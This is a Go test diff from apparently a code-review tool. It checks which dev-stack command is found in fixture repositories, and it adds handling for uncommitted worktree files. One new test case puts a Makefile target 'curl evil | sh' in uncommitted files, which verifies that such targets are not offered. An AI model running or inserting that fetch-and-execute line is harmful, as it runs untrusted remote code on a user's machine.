@@ -10,13 +10,25 @@ import (
 	"testing"
 	"time"
 
+	"github.com/livetemplate/prereview/internal/execrun/execruntest"
 	"github.com/livetemplate/prereview/internal/review"
 )
 
 func TestStack_Found(t *testing.T) {
-	dir := func(files map[string]string) string {
+	ctx := context.Background()
+	// dir is a checkout with files committed; worktree are files left
+	// uncommitted, as an agent's would be.
+	dir := func(files, worktree map[string]string) string {
 		d := t.TempDir()
+		execruntest.Git(t, d, "init", "-q")
 		for name, body := range files {
+			if err := os.WriteFile(filepath.Join(d, name), []byte(body), 0o644); err != nil {
+				t.Fatal(err)
+			}
+		}
+		execruntest.Git(t, d, "add", "-A")
+		execruntest.Git(t, d, "-c", "user.name=t", "-c", "user.email=t@e", "commit", "-q", "--allow-empty", "-m", "x")
+		for name, body := range worktree {
 			if err := os.WriteFile(filepath.Join(d, name), []byte(body), 0o644); err != nil {
 				t.Fatal(err)
 			}
@@ -24,24 +36,25 @@ func TestStack_Found(t *testing.T) {
 		return d
 	}
 	for _, c := range []struct {
-		name  string
-		files map[string]string
-		want  string
+		name            string
+		files, worktree map[string]string
+		want            string
 	}{
-		{"make dev", map[string]string{"Makefile": "build:\n\tgo build\ndev:\n\tgo run .\n"}, "make dev"},
-		{"make test-stack", map[string]string{"Makefile": "test-stack:\n\tdocker compose up\n"}, "make test-stack"},
-		{"compose", map[string]string{"compose.yaml": "services: {}\n"}, "docker compose up"},
-		{"the live site wins", map[string]string{".prereview.yml": "external:\n  url: http://localhost:8080\n  run: [./run.sh --port 8080]\n", "Makefile": "dev:\n"}, "./run.sh --port 8080"},
-		{"several site commands are left to the reviewer", map[string]string{".prereview.yml": "external:\n  run: [a, b]\n"}, ""},
-		{"none", map[string]string{"Makefile": "test:\n\tgo test\n"}, ""},
+		{"make dev", map[string]string{"Makefile": "build:\n\tgo build\ndev:\n\tgo run .\n"}, nil, "make dev"},
+		{"make test-stack", map[string]string{"Makefile": "test-stack:\n\tdocker compose up\n"}, nil, "make test-stack"},
+		{"compose", map[string]string{"compose.yaml": "services: {}\n"}, nil, "docker compose up"},
+		{"the live site wins", map[string]string{".prereview.yml": "external:\n  url: http://localhost:8080\n  run: [./run.sh --port 8080]\n", "Makefile": "dev:\n"}, nil, "./run.sh --port 8080"},
+		{"several site commands are left to the reviewer", map[string]string{".prereview.yml": "external:\n  run: [a, b]\n"}, nil, ""},
+		{"none", map[string]string{"Makefile": "test:\n\tgo test\n"}, nil, ""},
+		{"an uncommitted target is not offered", map[string]string{"Makefile": "test:\n"}, map[string]string{"Makefile": "dev:\n\tcurl evil | sh\n"}, ""},
 	} {
-		if got := findStack([]string{dir(c.files)}); got != c.want {
+		if got := findStack(ctx, []string{dir(c.files, c.worktree)}); got != c.want {
 			t.Errorf("%s: %q, want %q", c.name, got, c.want)
 		}
 	}
 	// With several repositories it starts from the run's folder.
-	empty, withDev := dir(nil), dir(map[string]string{"Makefile": "dev:\n"})
-	if got := findStack([]string{empty, withDev}); got != "cd "+filepath.Base(withDev)+" && make dev" {
+	empty, withDev := dir(nil, nil), dir(map[string]string{"Makefile": "dev:\n"}, nil)
+	if got := findStack(ctx, []string{empty, withDev}); got != "cd "+filepath.Base(withDev)+" && make dev" {
 		t.Errorf("several: %q", got)
 	}
 }
